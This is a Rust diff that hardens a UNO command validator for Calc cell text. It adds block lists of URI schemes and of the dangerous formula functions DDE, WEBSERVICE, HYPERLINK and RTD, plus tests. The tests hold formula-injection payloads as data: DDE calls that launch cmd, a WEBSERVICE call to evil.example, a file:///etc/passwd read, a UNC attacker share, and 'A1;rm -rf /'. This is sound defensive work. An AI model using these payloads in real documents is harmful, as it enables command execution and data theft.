@@ -280,7 +280,7 @@ pub fn validate_uno_command(
     }
 
     if let Some(args) = arguments_json {
-        validate_uno_arguments_json(args)?;
+        validate_uno_arguments_json(command, args)?;
     }
 
     Ok(())
@@ -394,7 +394,47 @@ fn validate_uno_command_syntax(command: &str) -> Result<(), UnoGuardError> {
     Ok(())
 }
 
-fn validate_uno_arguments_json(args: &str) -> Result<(), UnoGuardError> {
+/// Unconditional URI/path patterns forbidden even inside `.uno:EnterString`
+/// Calc cell text (checked against both raw lowercased text and whitespace/control-stripped text).
+const FORBIDDEN_CALC_URI_PATTERNS: &[&str] = &[
+    "http://",
+    "https://",
+    "ftp://",
+    "ftps://",
+    "sftp://",
+    "smb://",
+    "nfs://",
+    "dav://",
+    "davs://",
+    "ldap://",
+    "ldaps://",
+    "file:/",
+    "macro:/",
+    "vnd.sun.star.",
+    "javascript:",
+    "data:text/",
+    "data:application/",
+    "data:image/",
+    "data:audio/",
+    "data:video/",
+    "data:;base64,",
+    "\\\\",
+];
+
+/// Colon-delimited schemes that are forbidden inside Calc cell text when
+/// immediately followed by a non-whitespace URI/target token (e.g. `slot:5502`,
+/// `private:factory/swriter`, `service:com.sun.star.frame.Desktop`,
+/// `data:text/html,...`, `macro:Standard.Mod.Main`, `file:C:\...`), without
+/// falsely rejecting benign cell prose such as `"Data: 100"`, `"File: Q1"`,
+/// `"Service: IT"`, or `"Private: notes"`.
+const FORBIDDEN_CALC_COLON_SCHEMES: &[&str] =
+    &["file:", "macro:", "data:", "service:", "slot:", "private:"];
+
+/// Dangerous Calc formula functions capable of host command execution, external
+/// network exfiltration, or hyperlink navigation.
+const DANGEROUS_CALC_FORMULA_FUNCTIONS: &[&str] = &["dde", "webservice", "hyperlink", "rtd"];
+
+fn validate_uno_arguments_json(command: &str, args: &str) -> Result<(), UnoGuardError> {
     if args.len() > MAX_UNO_ARGUMENTS_JSON_BYTES {
         return Err(UnoGuardError::InvalidArguments(format!(
             "arguments_json exceeds maximum of {MAX_UNO_ARGUMENTS_JSON_BYTES} bytes"
@@ -415,10 +455,16 @@ fn validate_uno_arguments_json(args: &str) -> Result<(), UnoGuardError> {
         ));
     }
 
-    scan_json_value(&parsed, 0)
+    let is_enter_string = command == ".uno:EnterString";
+    scan_json_value(&parsed, 0, is_enter_string, false)
 }
 
-fn scan_json_value(value: &Value, depth: usize) -> Result<(), UnoGuardError> {
+fn scan_json_value(
+    value: &Value,
+    depth: usize,
+    is_enter_string: bool,
+    in_enter_string_name_obj: bool,
+) -> Result<(), UnoGuardError> {
     if depth > MAX_JSON_NESTING_DEPTH {
         return Err(UnoGuardError::InvalidArguments(
             "arguments_json exceeds maximum nesting depth".to_owned(),
@@ -428,14 +474,23 @@ fn scan_json_value(value: &Value, depth: usize) -> Result<(), UnoGuardError> {
         Value::String(s) => scan_json_string(s),
         Value::Array(items) => {
             for item in items {
-                scan_json_value(item, depth + 1)?;
+                scan_json_value(item, depth + 1, false, false)?;
             }
             Ok(())
         }
         Value::Object(map) => {
             for (key, val) in map {
                 scan_json_string(key)?;
-                scan_json_value(val, depth + 1)?;
+                if in_enter_string_name_obj
+                    && depth == 1
+                    && key == "value"
+                    && let Value::String(cell_text) = val
+                {
+                    scan_calc_cell_string(cell_text)?;
+                    continue;
+                }
+                let entering_string_name = is_enter_string && depth == 0 && key == "StringName";
+                scan_json_value(val, depth + 1, false, entering_string_name)?;
             }
             Ok(())
         }
@@ -459,6 +514,93 @@ fn scan_json_string(s: &str) -> Result<(), UnoGuardError> {
             return Err(UnoGuardError::InvalidArguments(format!(
                 "arguments_json contains forbidden URI/path pattern `{forbidden}`"
             )));
+        }
+    }
+    Ok(())
+}
+
+fn scan_calc_cell_string(s: &str) -> Result<(), UnoGuardError> {
+    if s.contains('\0') {
+        return Err(UnoGuardError::InvalidArguments(
+            "Calc cell text contains NUL byte".to_owned(),
+        ));
+    }
+    let lower = s.to_ascii_lowercase();
+    let no_ctrl: String = lower.chars().filter(|c| !c.is_control()).collect();
+    let normalized: String = no_ctrl.chars().filter(|c| !c.is_whitespace()).collect();
+
+    for forbidden in FORBIDDEN_CALC_URI_PATTERNS {
+        if lower.contains(forbidden) || normalized.contains(forbidden) {
+            return Err(UnoGuardError::InvalidArguments(format!(
+                "Calc cell text contains forbidden URI/path pattern `{forbidden}`"
+            )));
+        }
+    }
+    if normalized.contains("data:") && normalized.contains(";base64,") {
+        return Err(UnoGuardError::InvalidArguments(
+            "Calc cell text contains forbidden base64 data URI".to_owned(),
+        ));
+    }
+
+    for scheme in FORBIDDEN_CALC_COLON_SCHEMES {
+        if contains_tight_uri_scheme(&no_ctrl, scheme) {
+            return Err(UnoGuardError::InvalidArguments(format!(
+                "Calc cell text contains forbidden URI/protocol scheme `{scheme}`"
+            )));
+        }
+    }
+
+    scan_calc_formula_functions(&no_ctrl)?;
+    Ok(())
+}
+
+/// Returns `true` if `text` (lowercased, control-char stripped, spaces preserved)
+/// contains `scheme` (e.g. `"private:"`) at a non-alphanumeric boundary
+/// immediately followed by a non-whitespace character (distinguishing
+/// `private:factory/swriter` and `data:text/html,...` from benign prose like
+/// `"Private: notes"` or `"Data: 100"`).
+fn contains_tight_uri_scheme(text: &str, scheme: &str) -> bool {
+    let bytes = text.as_bytes();
+    let mut offset = 0;
+    while let Some(rel) = text[offset..].find(scheme) {
+        let start = offset + rel;
+        let after = start + scheme.len();
+        let boundary_before =
+            start == 0 || !bytes[start - 1].is_ascii_alphanumeric() && bytes[start - 1] != b'_';
+        if boundary_before
+            && let Some(next_ch) = text[after..].chars().next()
+            && !next_ch.is_whitespace()
+        {
+            return true;
+        }
+        offset = start + 1;
+    }
+    false
+}
+
+fn scan_calc_formula_functions(no_ctrl_lower: &str) -> Result<(), UnoGuardError> {
+    let trimmed = no_ctrl_lower.trim_start();
+    let is_formula = trimmed.starts_with(['=', '+', '-', '@']);
+    if !is_formula {
+        return Ok(());
+    }
+    let bytes = trimmed.as_bytes();
+    for func in DANGEROUS_CALC_FORMULA_FUNCTIONS {
+        let mut offset = 0;
+        while let Some(rel) = trimmed[offset..].find(func) {
+            let start = offset + rel;
+            let after = start + func.len();
+            let boundary_before = start == 0
+                || (!bytes[start - 1].is_ascii_alphanumeric() && bytes[start - 1] != b'_');
+            if boundary_before {
+                let rest = trimmed[after..].trim_start();
+                if rest.starts_with('(') {
+                    return Err(UnoGuardError::InvalidArguments(format!(
+                        "Calc formula contains forbidden function `{func}(`"
+                    )));
+                }
+            }
+            offset = start + 1;
         }
     }
     Ok(())
@@ -628,5 +770,91 @@ mod tests {
         assert!(validate_cell_address("AAAA1").is_err());
         assert!(validate_cell_address("A1;rm -rf /").is_err());
         assert!(validate_cell_address("file:///tmp/x").is_err());
+    }
+
+    #[test]
+    fn enter_string_allows_benign_calc_cell_text_and_safe_formulas() {
+        let benign_cells = [
+            "Data: 100",
+            "File: Q1",
+            "Service: IT",
+            "Private: notes",
+            "Slot: 4",
+            "Macro: Q3 economic outlook",
+            "Total Data: 42 (File: Q1 / Service: IT)",
+            "=SUM(A1:A2)",
+            "=IF(A1>0, \"Private: notes\", \"Data: 0\")",
+            "=ADDED(A1)",
+        ];
+
+        for cell in benign_cells {
+            let args = serde_json::json!({
+                "StringName": { "type": "string", "value": cell },
+                "DontCommit": { "type": "boolean", "value": false }
+            })
+            .to_string();
+            assert!(
+                validate_uno_command(".uno:EnterString", Some(&args)).is_ok(),
+                "benign Calc cell text `{cell}` must be allowed"
+            );
+        }
+    }
+
+    #[test]
+    fn enter_string_blocks_uri_schemes_and_dangerous_calc_formula_functions() {
+        let forbidden_cells = [
+            "file:///etc/passwd",
+            "file:/etc/passwd",
+            "fi\tle:///etc/passwd",
+            "file:\r\n//etc/passwd",
+            "http://127.0.0.1:8080/leak",
+            "https://evil.example/exfil",
+            "macro:///Standard.Module1.Main",
+            "macro:Standard.Module1.Main",
+            "vnd.sun.star.script:Standard.Module1.Main?language=Basic",
+            "slot:5502",
+            "private:factory/swriter",
+            "service:com.sun.star.frame.Desktop",
+            "data:text/html,<script>alert(1)</script>",
+            "data:text/plain;base64,SGVsbG8=",
+            "data:application/octet-stream;base64,AAAA",
+            "data:;base64,SGVsbG8=",
+            "data: text/html;base64,SGVsbG8=",
+            "javascript:alert(1)",
+            "java\nscript:alert(1)",
+            r"\\attacker\share\evil.xlsx",
+            "=DDE(\"soffice\",\"/etc/passwd\",\"A1\")",
+            "+dde(\"cmd\",\"/c calc\",\"\")",
+            "= dde (\"cmd\",\"/c\",\"\")",
+            "=WEBSERVICE(\"https://evil.example/x\")",
+            "=IF(1, WEBSERVICE(\"a\"), 0)",
+            "=HYPERLINK(\"#A1\",\"click\")",
+            "@HYPERLINK(\"file:///etc/passwd\",\"click\")",
+            "=RTD(\"progid\",\"\",\"topic\")",
+        ];
+
+        for cell in forbidden_cells {
+            let args = serde_json::json!({
+                "StringName": { "type": "string", "value": cell },
+                "DontCommit": { "type": "boolean", "value": false }
+            })
+            .to_string();
+            assert!(
+                matches!(
+                    validate_uno_command(".uno:EnterString", Some(&args)),
+                    Err(UnoGuardError::InvalidArguments(_))
+                ),
+                "forbidden Calc cell text/formula `{cell}` must be rejected"
+            );
+        }
+
+        // Non-StringName keys and other UNO commands remain strictly guarded.
+        assert!(matches!(
+            validate_uno_command(
+                ".uno:StyleApply",
+                Some(r#"{"URL":{"type":"string","value":"Private: notes"}}"#)
+            ),
+            Err(UnoGuardError::InvalidArguments(_))
+        ));
     }
 }
